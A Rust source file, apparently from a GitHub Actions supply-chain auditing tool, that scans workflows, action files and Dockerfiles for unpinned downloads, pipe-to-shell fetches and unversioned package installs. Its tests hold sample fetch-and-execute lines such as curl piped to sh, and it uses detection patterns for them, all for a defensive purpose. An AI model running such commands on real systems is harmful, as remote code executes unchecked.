@@ -1,0 +1,2475 @@
+use anyhow::{Context, Result};
+use serde_norway::Value;
+use std::collections::HashSet;
+use std::path::Path;
+use std::process::ExitCode;
+use std::sync::Arc;
+use tokio::sync::Semaphore;
+
+use crate::audit_patterns::{
+    self, DOCKER_PATTERNS, DOCKER_URL_PATTERNS, JS_PATTERNS, JS_URL_PATTERNS,
+    PS_INSTALL_MODULE_UNVERSIONED, PY_PATTERNS, PY_URL_PATTERNS, Pattern,
+    SH_CARGO_INSTALL_UNVERSIONED, SH_GEM_INSTALL_UNVERSIONED, SH_GH_RELEASE_LATEST, SH_GIT_CLONE,
+    SH_NPM_UNVERSIONED, SH_NPX_UNVERSIONED, SH_PIP_GIT_URL_UNVERSIONED, SH_PIP_UNVERSIONED,
+    SHELL_PATTERNS, SHELL_PIPE_PATTERNS, SHELL_URL_PATTERNS, cargo_install_has_version,
+    category_str, extract_urls, gem_install_has_version, gh_release_has_tag,
+    git_clone_has_pinned_ref, has_checksum_verify, has_git_checkout_sha, npm_install_has_version,
+    npx_has_version, pip_git_url_has_ref, pip_install_has_version, ps_install_has_required_version,
+    url_has_version,
+};
+use crate::audited_actions::{AuditSource, AuditedActions};
+use crate::auth;
+use crate::config::Config;
+use crate::github::GitHubClient;
+use crate::output::{self, AuditFinding, AuditMatch, AuditReport};
+use crate::workflow::{self, ActionRef};
+use colored::Colorize;
+
+/// Accumulates findings and (when verbose) allowed matches during a scan.
+///
+/// `push_allowed` is a no-op when `verbose` is false, so callers can record
+/// matches unconditionally without caring about the flag.
+pub struct AuditCollector {
+    pub findings: Vec<AuditFinding>,
+    pub allowed: Vec<AuditMatch>,
+    pub verbose: bool,
+}
+
+impl AuditCollector {
+    pub fn new(verbose: bool) -> Self {
+        Self {
+            findings: Vec::new(),
+            allowed: Vec::new(),
+            verbose,
+        }
+    }
+
+    pub fn push_finding(&mut self, finding: AuditFinding) {
+        self.findings.push(finding);
+    }
+
+    pub fn push_allowed(&mut self, allowed: AuditMatch) {
+        if self.verbose {
+            self.allowed.push(allowed);
+        }
+    }
+}
+
+pub async fn run(
+    repo_root: &Path,
+    json: bool,
+    sarif: bool,
+    verbose: bool,
+    config: &Config,
+) -> Result<ExitCode> {
+    // Machine-readable formats must keep stdout clean.
+    let quiet = json || sarif;
+
+    let token = auth::resolve_token().await;
+    let client = token.as_ref().map(|t| GitHubClient::new(t.clone()));
+    let had_token = client.is_some();
+
+    let files = workflow::find_workflows(repo_root)?;
+    let mut collector = AuditCollector::new(verbose);
+    let mut scanned_actions: HashSet<String> = HashSet::new();
+    let mut audited = AuditedActions::new(config.fetch_remote);
+    let mut audited_bundled = 0usize;
+    let mut audited_local_cache = 0usize;
+    let mut audited_remote = 0usize;
+    let mut scanned_fresh = 0usize;
+    let mut scanned_unpinned_branch = 0usize;
+    let mut scanned_unpinned_sliding = 0usize;
+    let mut ignored = 0usize;
+
+    for file in &files {
+        let display_name = workflow::display_path(file, repo_root);
+        if !quiet {
+            eprintln!("Scanning {display_name}");
+        }
+
+        let content = match std::fs::read_to_string(file) {
+            Ok(content) => content,
+            Err(e) => {
+                // One unreadable/non-UTF-8 workflow shouldn't abort the scan.
+                eprintln!("  {} {display_name}: {e}", "skipped".yellow());
+                continue;
+            }
+        };
+
+        match extract_run_blocks(file, &content) {
+            Ok(run_blocks) => {
+                for (line_offset, run_content) in &run_blocks {
+                    scan_shell_content(
+                        run_content,
+                        &display_name,
+                        *line_offset,
+                        "",
+                        &mut collector,
+                        config,
+                    );
+                }
+            }
+            Err(e) => {
+                // Unparsable YAML shouldn't sink the scan; the `uses:` regex
+                // scan below still runs.
+                eprintln!(
+                    "  {} run-block scan of {display_name}: {e}",
+                    "skipped".yellow()
+                );
+            }
+        }
+
+        if let Some(client) = &client {
+            let actions = workflow::scan_content(&content);
+            for action in &actions {
+                let key = format!("{}@{}", action.owner_repo(), action.ref_string);
+                if !scanned_actions.insert(key) {
+                    continue;
+                }
+
+                if config.is_action_ignored(&action.owner_repo()) {
+                    ignored += 1;
+                    if !quiet {
+                        eprintln!(
+                            "  {}@{} {}",
+                            action.full_name(),
+                            short_sha(&action.ref_string),
+                            "ignored".dimmed()
+                        );
+                    }
+                    continue;
+                }
+
+                if let Some(source) = audited
+                    .check(&action.owner, &action.repo, &action.ref_string)
+                    .await
+                {
+                    match source {
+                        AuditSource::Bundled => audited_bundled += 1,
+                        AuditSource::LocalCache => audited_local_cache += 1,
+                        AuditSource::Remote => audited_remote += 1,
+                    }
+                    if !quiet {
+                        eprintln!(
+                            "  {}@{} {} ({})",
+                            action.full_name(),
+                            short_sha(&action.ref_string),
+                            "audited".green(),
+                            source.label()
+                        );
+                    }
+                    continue;
+                }
+
+                let pinned = matches!(
+                    action.ref_type,
+                    workflow::RefType::Sha | workflow::RefType::Tag
+                );
+
+                if !quiet {
+                    if pinned {
+                        eprintln!(
+                            "  {} {}@{}",
+                            "Fetching".blue(),
+                            action.full_name(),
+                            short_sha(&action.ref_string)
+                        );
+                    } else {
+                        eprintln!(
+                            "  {} {}@{} {}",
+                            "Fetching".blue(),
+                            action.full_name(),
+                            short_sha(&action.ref_string),
+                            "(unpinned)".yellow()
+                        );
+                    }
+                }
+
+                let findings_before = collector.findings.len();
+                match scan_action_source(client, action, &mut collector, config).await {
+                    Ok(()) => {
+                        match action.ref_type {
+                            workflow::RefType::Sha | workflow::RefType::Tag => {
+                                scanned_fresh += 1;
+                            }
+                            workflow::RefType::SlidingTag => {
+                                scanned_unpinned_sliding += 1;
+                            }
+                            workflow::RefType::Branch => {
+                                scanned_unpinned_branch += 1;
+                            }
+                        }
+                        // Tag every finding produced by this remote scan with the
+                        // workflow file and `uses:` line that loaded the action, so
+                        // downstream consumers (e.g. SARIF) can anchor the result
+                        // inside the scanning repo.
+                        for finding in collector.findings.iter_mut().skip(findings_before) {
+                            finding.workflow_file = Some(display_name.clone());
+                            finding.workflow_line = Some(action.line_number);
+                        }
+                        if collector.findings.len() == findings_before
+                            && action.ref_type == workflow::RefType::Sha
+                        {
+                            let tag = action.tag_comment.as_deref().unwrap_or(&action.ref_string);
+                            audited.cache_clean(
+                                &action.owner,
+                                &action.repo,
+                                &action.ref_string,
+                                tag,
+                            );
+                        }
+                    }
+                    Err(e) => {
+                        eprintln!("warning: could not scan {}: {e}", action.full_name());
+                    }
+                }
+            }
+        }
+    }
+
+    if !quiet && !files.is_empty() {
+        eprintln!();
+    }
+
+    collector.findings.retain(|f| {
+        config.meets_severity(&f.severity) && !config.is_pattern_ignored(&f.description)
+    });
+
+    collector
+        .findings
+        .sort_by_key(|f| match f.severity.as_str() {
+            "high" => 0,
+            "medium" => 1,
+            _ => 2,
+        });
+
+    let has_findings = !collector.findings.is_empty();
+    let report = AuditReport {
+        actions_scanned: scanned_actions.len(),
+        findings: collector.findings,
+        allowed: collector.allowed,
+        had_token,
+        audited_bundled,
+        audited_local_cache,
+        audited_remote,
+        scanned_fresh,
+        scanned_unpinned_branch,
+        scanned_unpinned_sliding,
+        ignored,
+    };
+
+    if sarif {
+        report.print_sarif();
+    } else if json {
+        report.print_json();
+    } else {
+        report.print_human(verbose);
+    }
+
+    if has_findings {
+        Ok(ExitCode::from(1))
+    } else {
+        Ok(ExitCode::SUCCESS)
+    }
+}
+
+pub fn extract_run_blocks(path: &Path, content: &str) -> Result<Vec<(usize, String)>> {
+    let yaml: Value =
+        serde_norway::from_str(content).with_context(|| format!("parsing {}", path.display()))?;
+
+    let mut blocks = Vec::new();
+    let mut cursor: usize = 0; // 0-based line index, monotonically advancing
+
+    // Walk jobs.*.steps[].run. serde_norway's Mapping preserves insertion
+    // order, so iterating here visits `run:` blocks in document order and we
+    // can anchor each one at the next matching line, never earlier ones.
+    if let Some(jobs) = yaml.get("jobs").and_then(|j| j.as_mapping()) {
+        for (_job_name, job) in jobs {
+            if let Some(steps) = job.get("steps").and_then(|s| s.as_sequence()) {
+                for step in steps {
+                    if let Some(run) = step.get("run").and_then(|r| r.as_str()) {
+                        let (line, next_cursor) = find_run_line(content, run, cursor);
+                        cursor = next_cursor;
+                        blocks.push((line, run.to_string()));
+                    }
+                }
+            }
+        }
+    }
+
+    Ok(blocks)
+}
+
+/// Locate the 1-based line of `run_content` in the raw file, starting the
+/// search at `start` (0-based). Returns the line and the cursor to start the
+/// next search at. A zero line means "not found"; the cursor is preserved.
+///
+/// Prefers an exact trimmed-line match so `echo hello` does not steal the
+/// position of a longer line like `    echo hello world` that appears first.
+/// Falls back to `contains` if no exact match is found past the cursor, which
+/// preserves the prior behavior for run blocks that serde_norway normalized.
+fn find_run_line(file_content: &str, run_content: &str, start: usize) -> (usize, usize) {
+    let Some(first_line) = run_content.lines().next() else {
+        return (0, start);
+    };
+    let trimmed = first_line.trim();
+    if trimmed.is_empty() {
+        return (0, start);
+    }
+    let mut contains_hit: Option<usize> = None;
+    for (i, line) in file_content.lines().enumerate().skip(start) {
+        if line.trim() == trimmed {
+            return (i + 1, i + 1);
+        }
+        if contains_hit.is_none() && line.contains(trimmed) {
+            contains_hit = Some(i);
+        }
+    }
+    match contains_hit {
+        Some(i) => (i + 1, i + 1),
+        None => (0, start),
+    }
+}
+
+/// Whether a shell source line is a pure comment and thus never executed.
+/// Trailing comments on a command line are not covered — stripping an
+/// unquoted `#` would require full shell tokenization and risks hiding a
+/// real payload embedded in a quoted string.
+fn is_shell_comment_line(line: &str) -> bool {
+    line.trim_start().starts_with('#')
+}
+
+/// Join shell lines ending in `\` into a single logical line, anchored at the
+/// 0-based index of the first physical line.
+fn join_continuations(content: &str) -> Vec<(usize, String)> {
+    let mut out: Vec<(usize, String)> = Vec::new();
+    let mut pending: Option<(usize, String)> = None;
+    for (i, raw) in content.lines().enumerate() {
+        let trimmed_end = raw.trim_end();
+        // A comment never continues onto the next line — a trailing backslash
+        // is just comment text, so the next line is a new command. Joining it
+        // into the comment would hide it from the scan.
+        let is_continuation =
+            trimmed_end.ends_with('\\') && !(pending.is_none() && is_shell_comment_line(raw));
+        let body = if is_continuation {
+            &trimmed_end[..trimmed_end.len() - 1]
+        } else {
+            raw
+        };
+        match pending.as_mut() {
+            Some((_, buf)) => {
+                buf.push(' ');
+                buf.push_str(body.trim());
+            }
+            None => {
+                pending = Some((i, body.to_string()));
+            }
+        }
+        if !is_continuation && let Some((start, buf)) = pending.take() {
+            out.push((start, buf));
+        }
+    }
+    if let Some(p) = pending {
+        out.push(p);
+    }
+    out
+}
+
+pub fn scan_shell_content(
+    content: &str,
+    source_file: &str,
+    base_line: usize,
+    action_name: &str,
+    collector: &mut AuditCollector,
+    config: &Config,
+) {
+    // All passes scan logical lines — a command split across physical lines
+    // with trailing backslashes is one shell command, and scanning the pieces
+    // separately would let `curl … \` + `<url>` evade every two-part pattern.
+    let logical = join_continuations(content);
+
+    // Pipe-to-shell pass runs first so its findings land before `findings_before`
+    // and escape the checksum downgrade loop below.
+    let mut pipe_shell_lines: HashSet<usize> = HashSet::new();
+    for (start, joined) in &logical {
+        if is_shell_comment_line(joined) {
+            continue;
+        }
+        let line_num = base_line + start;
+        let before = collector.findings.len();
+        check_patterns(
+            &SHELL_PIPE_PATTERNS,
+            joined,
+            source_file,
+            line_num,
+            action_name,
+            collector,
+        );
+        if collector.findings.len() > before {
+            pipe_shell_lines.insert(line_num);
+        }
+    }
+
+    let findings_before = collector.findings.len();
+
+    for (li, (start, line)) in logical.iter().enumerate() {
+        let line = line.as_str();
+        if is_shell_comment_line(line) {
+            continue;
+        }
+        let line_num = base_line + start;
+        if pipe_shell_lines.contains(&line_num) {
+            continue;
+        }
+
+        let before = collector.findings.len();
+        check_patterns(
+            &SHELL_PATTERNS,
+            line,
+            source_file,
+            line_num,
+            action_name,
+            collector,
+        );
+        let shell_matched = collector.findings.len() > before;
+
+        // A `/latest/` URL already triggers the high-severity SH_*_LATEST rule
+        // in SHELL_PATTERNS. Running SHELL_URL_PATTERNS on the same line would
+        // re-flag it as a medium unversioned URL — duplicate noise.
+        if !shell_matched {
+            check_url_patterns(
+                &SHELL_URL_PATTERNS,
+                line,
+                source_file,
+                line_num,
+                action_name,
+                collector,
+                config,
+            );
+        }
+
+        if SH_GH_RELEASE_LATEST.is_match(line) && !gh_release_has_tag(line) {
+            collector.push_finding(AuditFinding {
+                severity: output::severity_str(&audit_patterns::Severity::Medium).to_string(),
+                category: category_str(&audit_patterns::Category::ShellFetch).to_string(),
+                action: action_name.to_string(),
+                source_file: source_file.to_string(),
+                line: Some(line_num),
+                pattern_matched: line.trim().to_string(),
+                description: "gh release download without pinned version".to_string(),
+                workflow_file: None,
+                workflow_line: None,
+            });
+        }
+
+        if SH_GIT_CLONE.is_match(line) && !git_clone_has_pinned_ref(line) {
+            // Offset 0 covers a one-liner `git clone … && git checkout <sha>`,
+            // which pins the content just as deterministically.
+            let has_sha_checkout = (0..=3).any(|offset| {
+                li + offset < logical.len() && has_git_checkout_sha(&logical[li + offset].1)
+            });
+
+            if has_sha_checkout {
+                collector.push_allowed(AuditMatch {
+                    severity: output::severity_str(&audit_patterns::Severity::Medium).to_string(),
+                    category: category_str(&audit_patterns::Category::ShellFetch).to_string(),
+                    action: action_name.to_string(),
+                    source_file: source_file.to_string(),
+                    line: Some(line_num),
+                    pattern_matched: line.trim().to_string(),
+                    reason: "followed by SHA checkout".to_string(),
+                });
+            } else {
+                collector.push_finding(AuditFinding {
+                    severity: output::severity_str(&audit_patterns::Severity::Medium).to_string(),
+                    category: category_str(&audit_patterns::Category::ShellFetch).to_string(),
+                    action: action_name.to_string(),
+                    source_file: source_file.to_string(),
+                    line: Some(line_num),
+                    pattern_matched: line.trim().to_string(),
+                    description: "git clone without pinned ref — clones HEAD of default branch"
+                        .to_string(),
+                    workflow_file: None,
+                    workflow_line: None,
+                });
+            }
+        }
+
+        if SH_PIP_UNVERSIONED.is_match(line) && !pip_install_has_version(line) {
+            push_pkg_finding(
+                "pip install without version pin",
+                audit_patterns::Severity::Low,
+                line,
+                source_file,
+                line_num,
+                action_name,
+                collector,
+            );
+        }
+        if SH_NPM_UNVERSIONED.is_match(line) && !npm_install_has_version(line) {
+            push_pkg_finding(
+                "npm install without version pin",
+                audit_patterns::Severity::Low,
+                line,
+                source_file,
+                line_num,
+                action_name,
+                collector,
+            );
+        }
+        if SH_CARGO_INSTALL_UNVERSIONED.is_match(line) && !cargo_install_has_version(line) {
+            push_pkg_finding(
+                "cargo install without --version pin",
+                audit_patterns::Severity::Low,
+                line,
+                source_file,
+                line_num,
+                action_name,
+                collector,
+            );
+        }
+        if SH_GEM_INSTALL_UNVERSIONED.is_match(line) && !gem_install_has_version(line) {
+            push_pkg_finding(
+                "gem install without version pin",
+                audit_patterns::Severity::Low,
+                line,
+                source_file,
+                line_num,
+                action_name,
+                collector,
+            );
+        }
+        if SH_NPX_UNVERSIONED.is_match(line) && !npx_has_version(line) {
+            push_pkg_finding(
+                "npx without version pin — fetches and executes latest on every run",
+                audit_patterns::Severity::Medium,
+                line,
+                source_file,
+                line_num,
+                action_name,
+                collector,
+            );
+        }
+        if PS_INSTALL_MODULE_UNVERSIONED.is_match(line) && !ps_install_has_required_version(line) {
+            push_pkg_finding(
+                "PowerShell Install-Module/Install-Script without -RequiredVersion",
+                audit_patterns::Severity::Medium,
+                line,
+                source_file,
+                line_num,
+                action_name,
+                collector,
+            );
+        }
+        if SH_PIP_GIT_URL_UNVERSIONED.is_match(line) && !pip_git_url_has_ref(line) {
+            push_pkg_finding(
+                "pip install git+URL without @<ref> — tracks default branch HEAD",
+                audit_patterns::Severity::Medium,
+                line,
+                source_file,
+                line_num,
+                action_name,
+                collector,
+            );
+        }
+    }
+
+    // Downgrade severity for findings followed by checksum verification.
+    // Pipe-shell findings sit below `findings_before`, so they are exempt.
+    // Offset 0 covers a one-liner `curl -o f … && sha256sum -c …`.
+    for finding in collector.findings.iter_mut().skip(findings_before) {
+        if let Some(finding_line) = finding.line {
+            let rel = finding_line.saturating_sub(base_line);
+            let Some(li) = logical.iter().position(|(start, _)| *start == rel) else {
+                continue;
+            };
+            for offset in 0..=3 {
+                if li + offset < logical.len() && has_checksum_verify(&logical[li + offset].1) {
+                    finding.severity = downgrade_severity(&finding.severity);
+                    finding.description = format!("{} (checksum verified)", finding.description);
+                    break;
+                }
+            }
+        }
+    }
+}
+
+fn downgrade_severity(severity: &str) -> String {
+    match severity {
+        "high" => "medium".to_string(),
+        "medium" => "low".to_string(),
+        _ => severity.to_string(),
+    }
+}
+
+/// Lines longer than this are treated as minified and split on `;` before scanning.
+const MINIFIED_LINE_THRESHOLD: usize = 500;
+
+fn scan_js_content(
+    content: &str,
+    source_file: &str,
+    action_name: &str,
+    collector: &mut AuditCollector,
+    config: &Config,
+) {
+    for (i, line) in content.lines().enumerate() {
+        let line_num = i + 1;
+
+        if line.len() > MINIFIED_LINE_THRESHOLD {
+            for segment in line.split(';') {
+                let segment = segment.trim();
+                if segment.is_empty() {
+                    continue;
+                }
+                check_patterns(
+                    &JS_PATTERNS,
+                    segment,
+                    source_file,
+                    line_num,
+                    action_name,
+                    collector,
+                );
+                check_url_patterns(
+                    &JS_URL_PATTERNS,
+                    segment,
+                    source_file,
+                    line_num,
+                    action_name,
+                    collector,
+                    config,
+                );
+            }
+        } else {
+            check_patterns(
+                &JS_PATTERNS,
+                line,
+                source_file,
+                line_num,
+                action_name,
+                collector,
+            );
+            check_url_patterns(
+                &JS_URL_PATTERNS,
+                line,
+                source_file,
+                line_num,
+                action_name,
+                collector,
+                config,
+            );
+        }
+    }
+}
+
+fn scan_py_content(
+    content: &str,
+    source_file: &str,
+    action_name: &str,
+    collector: &mut AuditCollector,
+    config: &Config,
+) {
+    for (i, line) in content.lines().enumerate() {
+        let line_num = i + 1;
+
+        check_patterns(
+            &PY_PATTERNS,
+            line,
+            source_file,
+            line_num,
+            action_name,
+            collector,
+        );
+        check_url_patterns(
+            &PY_URL_PATTERNS,
+            line,
+            source_file,
+            line_num,
+            action_name,
+            collector,
+            config,
+        );
+    }
+}
+
+fn scan_dockerfile_content(
+    content: &str,
+    source_file: &str,
+    action_name: &str,
+    collector: &mut AuditCollector,
+    config: &Config,
+) {
+    // Dockerfile RUN instructions lean heavily on trailing-backslash
+    // continuations; scan logical lines so a fetch split across physical
+    // lines is still seen whole.
+    let logical = join_continuations(content);
+
+    // Multi-stage builds name stages via `FROM … AS <name>`. Collect those
+    // names so a later `FROM <name>` is recognized as a stage reference, not an
+    // image pull — otherwise it false-positives as an untagged image.
+    let stage_names: HashSet<String> = logical
+        .iter()
+        .filter_map(|(_, line)| audit_patterns::dockerfile_stage_alias(line))
+        .collect();
+
+    // Escalate `RUN curl ... | sh` from medium (DOCKER_RUN_CURL) to high.
+    let mut pipe_shell_lines: HashSet<usize> = HashSet::new();
+    for (start, line) in &logical {
+        let line_num = start + 1;
+        let before = collector.findings.len();
+        check_patterns(
+            &SHELL_PIPE_PATTERNS,
+            line,
+            source_file,
+            line_num,
+            action_name,
+            collector,
+        );
+        if collector.findings.len() > before {
+            pipe_shell_lines.insert(line_num);
+        }
+    }
+
+    for (start, line) in &logical {
+        let line = line.as_str();
+        let line_num = start + 1;
+
+        if audit_patterns::DOCKER_FROM_DIGEST.is_match(line) {
+            continue;
+        }
+        if pipe_shell_lines.contains(&line_num) {
+            continue;
+        }
+        // `FROM <stage>` (an earlier build stage) and `FROM scratch` (the empty
+        // base) are not unpinned image pulls — there's nothing to pin.
+        if let Some(base) = audit_patterns::dockerfile_from_base(line)
+            && (base == "scratch" || stage_names.contains(&base))
+        {
+            continue;
+        }
+
+        check_patterns(
+            &DOCKER_PATTERNS,
+            line,
+            source_file,
+            line_num,
+            action_name,
+            collector,
+        );
+
+        check_url_patterns(
+            &DOCKER_URL_PATTERNS,
+            line,
+            source_file,
+            line_num,
+            action_name,
+            collector,
+            config,
+        );
+
+        if SH_GIT_CLONE.is_match(line) && !git_clone_has_pinned_ref(line) {
+            collector.push_finding(AuditFinding {
+                severity: output::severity_str(&audit_patterns::Severity::Medium).to_string(),
+                category: category_str(&audit_patterns::Category::DockerUnpinned).to_string(),
+                action: action_name.to_string(),
+                source_file: source_file.to_string(),
+                line: Some(line_num),
+                pattern_matched: line.trim().to_string(),
+                description: "git clone in Dockerfile without pinned ref".to_string(),
+                workflow_file: None,
+                workflow_line: None,
+            });
+        }
+    }
+}
+
+fn push_pkg_finding(
+    description: &str,
+    severity: audit_patterns::Severity,
+    line: &str,
+    source_file: &str,
+    line_num: usize,
+    action_name: &str,
+    collector: &mut AuditCollector,
+) {
+    collector.push_finding(AuditFinding {
+        severity: output::severity_str(&severity).to_string(),
+        category: category_str(&audit_patterns::Category::ShellFetch).to_string(),
+        action: action_name.to_string(),
+        source_file: source_file.to_string(),
+        line: Some(line_num),
+        pattern_matched: line.trim().to_string(),
+        description: description.to_string(),
+        workflow_file: None,
+        workflow_line: None,
+    });
+}
+
+fn check_url_patterns(
+    patterns: &[Pattern],
+    line: &str,
+    source_file: &str,
+    line_num: usize,
+    action_name: &str,
+    collector: &mut AuditCollector,
+    config: &Config,
+) {
+    for pattern in patterns {
+        if !pattern.regex.is_match(line) {
+            continue;
+        }
+        // Check EVERY URL, not just the first: a versioned/trusted decoy before
+        // the real fetch must not suppress the finding. Allowed only if all URLs
+        // are exempt; any unexempt one is a finding.
+        let mut allowed_reason: Option<&str> = None;
+        let mut dangerous = false;
+        for url in extract_urls(line) {
+            if url_has_version(url) {
+                allowed_reason.get_or_insert("versioned URL");
+            } else if config.is_host_trusted(url) {
+                allowed_reason.get_or_insert("trusted host");
+            } else if config.is_data_format_exempt(url) {
+                allowed_reason.get_or_insert("data format URL");
+            } else {
+                dangerous = true;
+                break;
+            }
+        }
+
+        if dangerous {
+            collector.push_finding(AuditFinding {
+                severity: output::severity_str(&pattern.severity).to_string(),
+                category: category_str(&pattern.category).to_string(),
+                action: action_name.to_string(),
+                source_file: source_file.to_string(),
+                line: Some(line_num),
+                pattern_matched: line.trim().to_string(),
+                description: pattern.description.to_string(),
+                workflow_file: None,
+                workflow_line: None,
+            });
+        } else if let Some(reason) = allowed_reason {
+            // All URLs exempt — record an allowed match (shown under --verbose).
+            collector.push_allowed(AuditMatch {
+                severity: output::severity_str(&pattern.severity).to_string(),
+                category: category_str(&pattern.category).to_string(),
+                action: action_name.to_string(),
+                source_file: source_file.to_string(),
+                line: Some(line_num),
+                pattern_matched: line.trim().to_string(),
+                reason: reason.to_string(),
+            });
+        }
+        // No URL on the line: nothing to record.
+    }
+}
+
+fn check_patterns(
+    patterns: &[Pattern],
+    line: &str,
+    source_file: &str,
+    line_num: usize,
+    action_name: &str,
+    collector: &mut AuditCollector,
+) {
+    for pattern in patterns {
+        if pattern.regex.is_match(line) {
+            collector.push_finding(AuditFinding {
+                severity: output::severity_str(&pattern.severity).to_string(),
+                category: category_str(&pattern.category).to_string(),
+                action: action_name.to_string(),
+                source_file: source_file.to_string(),
+                line: Some(line_num),
+                pattern_matched: line.trim().to_string(),
+                description: pattern.description.to_string(),
+                workflow_file: None,
+                workflow_line: None,
+            });
+        }
+    }
+}
+
+/// Third-party dependency dirs, not the action's own source. An action that
+/// commits `node_modules/` would otherwise cost thousands of per-file fetches
+/// for zero signal. `dist/` is excluded — a bundled `dist/index.js` is the
+/// code that actually runs and must still be scanned.
+const VENDORED_DIRS: &[&str] = &["node_modules", "site-packages", ".venv", "venv"];
+
+/// Matches whole path components, so `node_modules_helper.js` is not affected.
+fn is_vendored_path(path: &str) -> bool {
+    path.split('/')
+        .any(|component| VENDORED_DIRS.contains(&component))
+}
+
+/// Max action source files fetched concurrently. Bounds the fan-out so a
+/// file-heavy action doesn't burst into a rate-limit-exhausting wave.
+const MAX_CONCURRENT_FILE_FETCHES: usize = 8;
+
+/// Which scanner handles a given action source file.
+#[derive(Debug, Clone, Copy, PartialEq, Eq)]
+enum SourceFileKind {
+    ActionYml,
+    JavaScript,
+    Python,
+    Dockerfile,
+}
+
+/// Select the files in a fetched action tree worth scanning, each paired with
+/// the scanner that handles it, in tree order. Pure (no I/O) so the filtering
+/// — vendored-dir skips, subpath scoping, extension classification — is unit
+/// testable without a live GitHub client.
+fn select_source_files(
+    tree: &[crate::github::TreeEntry],
+    base: &str,
+) -> Vec<(String, SourceFileKind)> {
+    let mut targets = Vec::new();
+    for entry in tree {
+        if entry.entry_type != "blob" {
+            continue;
+        }
+        let path = &entry.path;
+        if is_vendored_path(path) {
+            continue;
+        }
+        if !base.is_empty() && !path.starts_with(base) {
+            continue;
+        }
+        let relative = if base.is_empty() {
+            path.as_str()
+        } else {
+            path.strip_prefix(base)
+                .unwrap_or(path)
+                .trim_start_matches('/')
+        };
+        let kind = if relative == "action.yml" || relative == "action.yaml" {
+            SourceFileKind::ActionYml
+        } else if path.ends_with(".js") || path.ends_with(".ts") {
+            SourceFileKind::JavaScript
+        } else if path.ends_with(".py") {
+            SourceFileKind::Python
+        } else if relative == "Dockerfile" || path.ends_with(".dockerfile") {
+            SourceFileKind::Dockerfile
+        } else {
+            continue;
+        };
+        targets.push((path.clone(), kind));
+    }
+    targets
+}
+
+async fn scan_action_source(
+    client: &GitHubClient,
+    action: &ActionRef,
+    collector: &mut AuditCollector,
+    config: &Config,
+) -> Result<()> {
+    let action_name = format!("{}@{}", action.full_name(), short_sha(&action.ref_string));
+    let tree = client
+        .fetch_tree(&action.owner, &action.repo, &action.ref_string)
+        .await?;
+
+    let base = action.subpath.as_deref().unwrap_or("");
+    let targets = select_source_files(&tree, base);
+    if targets.is_empty() {
+        return Ok(());
+    }
+
+    // Fetch file contents concurrently (bounded by a semaphore), then scan in
+    // tree order so findings are deterministic regardless of which fetch lands
+    // first. A failed fetch leaves `None` and is skipped, matching the previous
+    // per-file behavior.
+    let semaphore = Arc::new(Semaphore::new(MAX_CONCURRENT_FILE_FETCHES));
+    let mut fetches = tokio::task::JoinSet::new();
+    for (index, (path, _)) in targets.iter().enumerate() {
+        let client = client.clone();
+        let owner = action.owner.clone();
+        let repo = action.repo.clone();
+        let git_ref = action.ref_string.clone();
+        let path = path.clone();
+        let semaphore = Arc::clone(&semaphore);
+        fetches.spawn(async move {
+            let _permit = semaphore.acquire_owned().await.ok();
+            let content = client.fetch_file(&owner, &repo, &path, &git_ref).await.ok();
+            (index, content)
+        });
+    }
+
+    let mut contents: Vec<Option<String>> = vec![None; targets.len()];
+    while let Some(joined) = fetches.join_next().await {
+        if let Ok((index, content)) = joined {
+            contents[index] = content;
+        }
+    }
+
+    for ((path, kind), content) in targets.iter().zip(contents) {
+        let Some(content) = content else {
+            continue;
+        };
+        let source_label = format!("{} ({path})", action.full_name());
+        match kind {
+            SourceFileKind::ActionYml => {
+                if let Ok(yaml) = serde_norway::from_str::<Value>(&content) {
+                    scan_action_yml_runs(&yaml, &source_label, &action_name, collector, config);
+                }
+            }
+            SourceFileKind::JavaScript => {
+                scan_js_content(&content, &source_label, &action_name, collector, config);
+            }
+            SourceFileKind::Python => {
+                scan_py_content(&content, &source_label, &action_name, collector, config);
+            }
+            SourceFileKind::Dockerfile => {
+                scan_dockerfile_content(&content, &source_label, &action_name, collector, config);
+            }
+        }
+    }
+
+    Ok(())
+}
+
+fn scan_action_yml_runs(
+    yaml: &Value,
+    source_file: &str,
+    action_name: &str,
+    collector: &mut AuditCollector,
+    config: &Config,
+) {
+    // runs.steps[].run (composite actions)
+    if let Some(steps) = yaml
+        .get("runs")
+        .and_then(|r| r.get("steps"))
+        .and_then(|s| s.as_sequence())
+    {
+        for step in steps {
+            if let Some(run) = step.get("run").and_then(|r| r.as_str()) {
+                scan_shell_content(run, source_file, 0, action_name, collector, config);
+            }
+        }
+    }
+
+    // runs.args (some actions use shell: bash with inline scripts)
+    if let Some(args) = yaml
+        .get("runs")
+        .and_then(|r| r.get("args"))
+        .and_then(|a| a.as_str())
+    {
+        scan_shell_content(args, source_file, 0, action_name, collector, config);
+    }
+}
+
+fn short_sha(sha: &str) -> &str {
+    if sha.len() >= 7 { &sha[..7] } else { sha }
+}
+
+#[cfg(test)]
+mod tests {
+    use super::*;
+    use std::sync::LazyLock;
+
+    static DEFAULT_CONFIG: LazyLock<Config> = LazyLock::new(Config::default);
+
+    #[test]
+    fn collector_drops_allowed_when_not_verbose() {
+        let mut c = AuditCollector::new(false);
+        c.push_allowed(AuditMatch {
+            severity: "medium".into(),
+            category: "shell_fetch".into(),
+            action: String::new(),
+            source_file: "test".into(),
+            line: Some(1),
+            pattern_matched: "curl https://example.com/v1.2.3/foo".into(),
+            reason: "versioned URL".into(),
+        });
+        assert!(c.allowed.is_empty());
+    }
+
+    #[test]
+    fn collector_keeps_allowed_when_verbose() {
+        let mut c = AuditCollector::new(true);
+        c.push_allowed(AuditMatch {
+            severity: "medium".into(),
+            category: "shell_fetch".into(),
+            action: String::new(),
+            source_file: "test".into(),
+            line: Some(1),
+            pattern_matched: "curl https://example.com/v1.2.3/foo".into(),
+            reason: "versioned URL".into(),
+        });
+        assert_eq!(c.allowed.len(), 1);
+    }
+
+    #[test]
+    fn find_run_line_advances_past_earlier_match() {
+        // Two `run:` blocks both start with `echo hello`. The second one must
+        // map to its own line, not the first occurrence, so severity-downgrade
+        // windows and SARIF locations stay anchored correctly.
+        let yaml = "\
+jobs:
+  a:
+    steps:
+      - run: |
+          echo hello
+          curl https://example.com/install.sh | sh
+      - run: |
+          echo hello
+          curl https://example.com/install.sh | sh
+";
+        let (first, cursor) = find_run_line(yaml, "echo hello\n          curl ...", 0);
+        assert_eq!(first, 5, "first block should anchor at line 5");
+        let (second, _) = find_run_line(yaml, "echo hello\n          curl ...", cursor);
+        assert_eq!(
+            second, 8,
+            "second block must skip the first block's first-line match"
+        );
+    }
+
+    #[test]
+    fn find_run_line_empty_run_content() {
